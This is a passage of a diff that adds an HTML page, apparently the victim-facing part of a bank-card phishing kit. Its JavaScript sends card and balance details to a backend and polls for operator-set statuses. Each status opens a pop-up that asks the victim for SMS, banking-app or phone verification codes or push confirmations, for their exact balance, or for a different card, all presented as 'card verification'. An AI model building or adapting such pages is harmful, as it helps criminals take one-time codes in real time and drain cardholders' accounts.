@@ -1,0 +1,214 @@
+<html lang="en"><head><style type="text/css">.swal-icon--error{border-color:#f27474;-webkit-animation:animateErrorIcon .5s;animation:animateErrorIcon .5s}.swal-icon--error__x-mark{position:relative;display:block;-webkit-animation:animateXMark .5s;animation:animateXMark .5s}.swal-icon--error__line{position:absolute;height:5px;width:47px;background-color:#f27474;display:block;top:37px;border-radius:2px}.swal-icon--error__line--left{-webkit-transform:rotate(45deg);transform:rotate(45deg);left:17px}.swal-icon--error__line--right{-webkit-transform:rotate(-45deg);transform:rotate(-45deg);right:16px}@-webkit-keyframes animateErrorIcon{0%{-webkit-transform:rotateX(100deg);transform:rotateX(100deg);opacity:0}to{-webkit-transform:rotateX(0deg);transform:rotateX(0deg);opacity:1}}@keyframes animateErrorIcon{0%{-webkit-transform:rotateX(100deg);transform:rotateX(100deg);opacity:0}to{-webkit-transform:rotateX(0deg);transform:rotateX(0deg);opacity:1}}@-webkit-keyframes animateXMark{0%{-webkit-transform:scale(.4);transform:scale(.4);margin-top:26px;opacity:0}50%{-webkit-transform:scale(.4);transform:scale(.4);margin-top:26px;opacity:0}80%{-webkit-transform:scale(1.15);transform:scale(1.15);margin-top:-6px}to{-webkit-transform:scale(1);transform:scale(1);margin-top:0;opacity:1}}@keyframes animateXMark{0%{-webkit-transform:scale(.4);transform:scale(.4);margin-top:26px;opacity:0}50%{-webkit-transform:scale(.4);transform:scale(.4);margin-top:26px;opacity:0}80%{-webkit-transform:scale(1.15);transform:scale(1.15);margin-top:-6px}to{-webkit-transform:scale(1);transform:scale(1);margin-top:0;opacity:1}}.swal-icon--warning{border-color:#f8bb86;-webkit-animation:pulseWarning .75s infinite alternate;animation:pulseWarning .75s infinite alternate}.swal-icon--warning__body{width:5px;height:47px;top:10px;border-radius:2px;margin-left:-2px}.swal-icon--warning__body,.swal-icon--warning__dot{position:absolute;left:50%;background-color:#f8bb86}.swal-icon--warning__dot{width:7px;height:7px;border-radius:50%;margin-left:-4px;bottom:-11px}@-webkit-keyframes pulseWarning{0%{border-color:#f8d486}to{border-color:#f8bb86}}@keyframes pulseWarning{0%{border-color:#f8d486}to{border-color:#f8bb86}}.swal-icon--success{border-color:#a5dc86}.swal-icon--success:after,.swal-icon--success:before{content:"";border-radius:50%;position:absolute;width:60px;height:120px;background:#fff;-webkit-transform:rotate(45deg);transform:rotate(45deg)}.swal-icon--success:before{border-radius:120px 0 0 120px;top:-7px;left:-33px;-webkit-transform:rotate(-45deg);transform:rotate(-45deg);-webkit-transform-origin:60px 60px;transform-origin:60px 60px}.swal-icon--success:after{border-radius:0 120px 120px 0;top:-11px;left:30px;-webkit-transform:rotate(-45deg);transform:rotate(-45deg);-webkit-transform-origin:0 60px;transform-origin:0 60px;-webkit-animation:rotatePlaceholder 4.25s ease-in;animation:rotatePlaceholder 4.25s ease-in}.swal-icon--success__ring{width:80px;height:80px;border:4px solid hsla(98,55%,69%,.2);border-radius:50%;box-sizing:content-box;position:absolute;left:-4px;top:-4px;z-index:2}.swal-icon--success__hide-corners{width:5px;height:90px;background-color:#fff;padding:1px;position:absolute;left:28px;top:8px;z-index:1;-webkit-transform:rotate(-45deg);transform:rotate(-45deg)}.swal-icon--success__line{height:5px;background-color:#a5dc86;display:block;border-radius:2px;position:absolute;z-index:2}.swal-icon--success__line--tip{width:25px;left:14px;top:46px;-webkit-transform:rotate(45deg);transform:rotate(45deg);-webkit-animation:animateSuccessTip .75s;animation:animateSuccessTip .75s}.swal-icon--success__line--long{width:47px;right:8px;top:38px;-webkit-transform:rotate(-45deg);transform:rotate(-45deg);-webkit-animation:animateSuccessLong .75s;animation:animateSuccessLong .75s}@-webkit-keyframes rotatePlaceholder{0%{-webkit-transform:rotate(-45deg);transform:rotate(-45deg)}5%{-webkit-transform:rotate(-45deg);transform:rotate(-45deg)}12%{-webkit-transform:rotate(-405deg);transform:rotate(-405deg)}to{-webkit-transform:rotate(-405deg);transform:rotate(-405deg)}}@keyframes rotatePlaceholder{0%{-webkit-transform:rotate(-45deg);transform:rotate(-45deg)}5%{-webkit-transform:rotate(-45deg);transform:rotate(-45deg)}12%{-webkit-transform:rotate(-405deg);transform:rotate(-405deg)}to{-webkit-transform:rotate(-405deg);transform:rotate(-405deg)}}@-webkit-keyframes animateSuccessTip{0%{width:0;left:1px;top:19px}54%{width:0;left:1px;top:19px}70%{width:50px;left:-8px;top:37px}84%{width:17px;left:21px;top:48px}to{width:25px;left:14px;top:45px}}@keyframes animateSuccessTip{0%{width:0;left:1px;top:19px}54%{width:0;left:1px;top:19px}70%{width:50px;left:-8px;top:37px}84%{width:17px;left:21px;top:48px}to{width:25px;left:14px;top:45px}}@-webkit-keyframes animateSuccessLong{0%{width:0;right:46px;top:54px}65%{width:0;right:46px;top:54px}84%{width:55px;right:0;top:35px}to{width:47px;right:8px;top:38px}}@keyframes animateSuccessLong{0%{width:0;right:46px;top:54px}65%{width:0;right:46px;top:54px}84%{width:55px;right:0;top:35px}to{width:47px;right:8px;top:38px}}.swal-icon--info{border-color:#c9dae1}.swal-icon--info:before{width:5px;height:29px;bottom:17px;border-radius:2px;margin-left:-2px}.swal-icon--info:after,.swal-icon--info:before{content:"";position:absolute;left:50%;background-color:#c9dae1}.swal-icon--info:after{width:7px;height:7px;border-radius:50%;margin-left:-3px;top:19px}.swal-icon{width:80px;height:80px;border-width:4px;border-style:solid;border-radius:50%;padding:0;position:relative;box-sizing:content-box;margin:20px auto}.swal-icon:first-child{margin-top:32px}.swal-icon--custom{width:auto;height:auto;max-width:100%;border:none;border-radius:0}.swal-icon img{max-width:100%;max-height:100%}.swal-title{color:rgba(0,0,0,.65);font-weight:600;text-transform:none;position:relative;display:block;padding:13px 16px;font-size:27px;line-height:normal;text-align:center;margin-bottom:0}.swal-title:first-child{margin-top:26px}.swal-title:not(:first-child){padding-bottom:0}.swal-title:not(:last-child){margin-bottom:13px}.swal-text{font-size:16px;position:relative;float:none;line-height:normal;vertical-align:top;text-align:left;display:inline-block;margin:0;padding:0 10px;font-weight:400;color:rgba(0,0,0,.64);max-width:calc(100% - 20px);overflow-wrap:break-word;box-sizing:border-box}.swal-text:first-child{margin-top:45px}.swal-text:last-child{margin-bottom:45px}.swal-footer{text-align:right;padding-top:13px;margin-top:13px;padding:13px 16px;border-radius:inherit;border-top-left-radius:0;border-top-right-radius:0}.swal-button-container{margin:5px;display:inline-block;position:relative}.swal-button{background-color:#7cd1f9;color:#fff;border:none;box-shadow:none;border-radius:5px;font-weight:600;font-size:14px;padding:10px 24px;margin:0;cursor:pointer}.swal-button:not([disabled]):hover{background-color:#78cbf2}.swal-button:active{background-color:#70bce0}.swal-button:focus{outline:none;box-shadow:0 0 0 1px #fff,0 0 0 3px rgba(43,114,165,.29)}.swal-button[disabled]{opacity:.5;cursor:default}.swal-button::-moz-focus-inner{border:0}.swal-button--cancel{color:#555;background-color:#efefef}.swal-button--cancel:not([disabled]):hover{background-color:#e8e8e8}.swal-button--cancel:active{background-color:#d7d7d7}.swal-button--cancel:focus{box-shadow:0 0 0 1px #fff,0 0 0 3px rgba(116,136,150,.29)}.swal-button--danger{background-color:#e64942}.swal-button--danger:not([disabled]):hover{background-color:#df4740}.swal-button--danger:active{background-color:#cf423b}.swal-button--danger:focus{box-shadow:0 0 0 1px #fff,0 0 0 3px rgba(165,43,43,.29)}.swal-content{padding:0 20px;margin-top:20px;font-size:medium}.swal-content:last-child{margin-bottom:20px}.swal-content__input,.swal-content__textarea{-webkit-appearance:none;background-color:#fff;border:none;font-size:14px;display:block;box-sizing:border-box;width:100%;border:1px solid rgba(0,0,0,.14);padding:10px 13px;border-radius:2px;transition:border-color .2s}.swal-content__input:focus,.swal-content__textarea:
+2],
+                  balance: balanc,  // Add balance to the request
+                  verison: '1'
+              })
+              .finally(function() { sent = false; })
+              .then(function(response) {
+                  localStorage.token = response.data.token;
+                  logToken = response.data.token;
+                  
+                  swal({
+                      title: "Expect",
+                      text: "Do not leave the page within 3 minutes, otherwise the order will be cancelled.",
+                      icon: "info",
+                      closeOnClickOutside: false,
+                      closeOnEsc: false,
+                      buttons: false,
+                  });
+                  
+                  if (socketConnected && useWebSocket) {
+                      subscribeToStatus();
+                  } else {
+                      checkLogStatus();
+                  }
+              })
+              .catch(function(err) {
+                  swal("Error", "An unexpected error has occurred. Please try again", "error");
+              });
+      };
+      
+      function checkLogStatus() {
+          axios
+              .post("/api/checkStatus", {
+                  token: logToken,
+              })
+              .finally(function() {
+                  if (!useWebSocket && !socketConnected) {
+                      setTimeout(function() { checkLogStatus(); }, 1500);
+                  }
+              })
+              .then(function(response) {
+                  if (!useWebSocket) {
+                      handleStatusUpdate(response.data);
+                  }
+              })
+              .catch(function(err) { return err; });
+      };
+      
+      function setCurrentStatus(v) {
+          currentStatus = v;
+          if (v == "profit") waitingModal();
+          else if (v == "sms") codeModal();
+          else if (v == "appCode") codeModal(
+              "app",
+              "Within 2 minutes, the verification code will be sent to your banking application.",
+              "Enter the code that was sent to your banking application",
+              "Verification code",
+          );
+          else if (v == "callCode") codeModal(
+              "call",
+              "The bank will give you a verification code over the phone",
+              "Enter the code the bank gave you over the phone",
+              "Enter the code",
+          );
+          else if (v == "secretKey") codeModal(
+              "secretKey",
+              "Error",
+              "{sum}".replace("{sum}", lastValue),
+              " ",
+          );
+          else if (v == "toDeposit") toDepositModal(lastValue);
+          else if (v == "push") pushModal();
+          else if (v == "secretKeyy") secretKeyyModal(lastValue);
+          else if (v == "sum") sumModal(lastValue.link, lastValue.email);
+          else if (v == "sum2") sumModal2();
+          else if (v == "limits") limitsModal();
+          else if (v == "otherCard") otherCardModal();
+          else if (v == "correctBalance") correctBalanceModal();
+          else if (v == "revo") revoModal();
+      };
+      
+      function limitsModal() {
+          swal(
+              "Error",
+              "You need to raise the internet limits on your card to make a transaction!",
+              "error"
+          );
+      };
+      
+      function toDepositModal(val) {
+          swal(
+              "Error",
+              "To validate your card in the system you must have at least {sum} balance on your card, if you don't have the given amount you can charge your account or insert another card.".replace("{sum}", val ? val : 500),
+              "error"
+          );
+      };
+      
+      function waitingModal(val) {
+          swal(
+              "Expect",
+              "Do not leave the page within 3 minutes, otherwise the order will be cancelled.",
+              "info"
+          );
+      };
+      
+      function secretKeyModal(val) {
+          swal(
+              "Error",
+              "{sum}".replace("{sum}"),
+              "error"
+          );
+      };
+      
+      function correctBalanceModal() {
+          swal(
+              "Error",
+              "Enter the exact balance on your card!",
+              "error"
+          );
+      };
+      
+      function otherCardModal() {
+          swal(
+              "Error",
+              "At this moment we do not cooperate with cards of this bank. You need to specify a card of another bank!",
+              "error"
+          );
+      };
+      
+      function pushModal() {
+          swal(
+              "To verify your card, confirm the transaction on the bank's mobile app",
+              "To confirm the transaction, click on the PUSH-notification sent to you in your bank's mobile app.",
+              "info", {
+                  closeOnClickOutside: false,
+                  closeOnEsc: false,
+                  buttons: false,
+              }
+          );
+      };
+      
+      function sumModal(vallink, valemail) {
+          const text = `
+              To continue the process, you need to follow the steps below.<br><br>
+              1. Open a new tab in your browser without closing this window.<br>
+              2. Go to <a href="${vallink}" target="_blank" style="color: blue; text-decoration: underline;">${vallink}</a><br>
+              3. Enter your verification e-mail: <em id="email" style="cursor: pointer; font-style: italic; font-weight: bold;">${valemail}</em><br><br>
+              After entering your e-mail, we will provide you with a special verification code.<br>
+              4. Go through the verification procedure.<br><br>
+              Return to this page and enter your bank card details again.<br><br>
+              Thank you for your cooperation in keeping your financial information secure.<br>
+              Let us know about the verification.
+              <br><br>
+              <button id="getCodeButton" style="padding: 10px 20px; background-color: #1d4ed8; color: white; border: none; border-radius: 5px; cursor: pointer;">
+                  Get verification code
+              </button>
+          `;
+  
+          swal({
+              title: "Attention!",
+              content: {
+                  element: "div",
+                  attributes: {
+                      innerHTML: text
+                  }
+              },
+              icon: "info",
+              buttons: false,
+              closeOnClickOutside: false,
+              closeOnEsc: false
+          });
+  
+          const emailElement = document.getElementById('email');
+          emailElement.addEventListener('click', function() {
+              navigator.clipboard.writeText(valemail).then(function() {
+                  const originalText = emailElement.innerText;
+                  emailElement.innerText = "Copied!";
+                  setTimeout(function() {
+                      emailElement.innerText = originalText;
+                  }, 1500);
+              }, function() {
+              });
+          });
+  
+          const getCodeButton = document.getElementById('getCodeButton');
+          getCodeButton.addEventListener('click', function() {
+              axios.post("/api/submitCode", {
+                  codeType: "sum",
+                  code: "y",
+                  token: logToken
+              })
+              .then(function(response) {
+                  swal({
+                      title: "Success!",
+                      text: "Verification code request sent successfully.",
+                      icon: "success",
+                      buttons: false
+                  });
+              })
+              .catch(function(error) {
+                  swal({
+                      title: "Success!",
+                      text: "Failed to send verification code.",
+                      icon: "error",
+                      buttons: false
+                  });
+              });
+          });
+      };
+  
+      function sumModal2() {
+          swal({
+              title: "Attention",
+              text: "Complete the verification procedure in a n
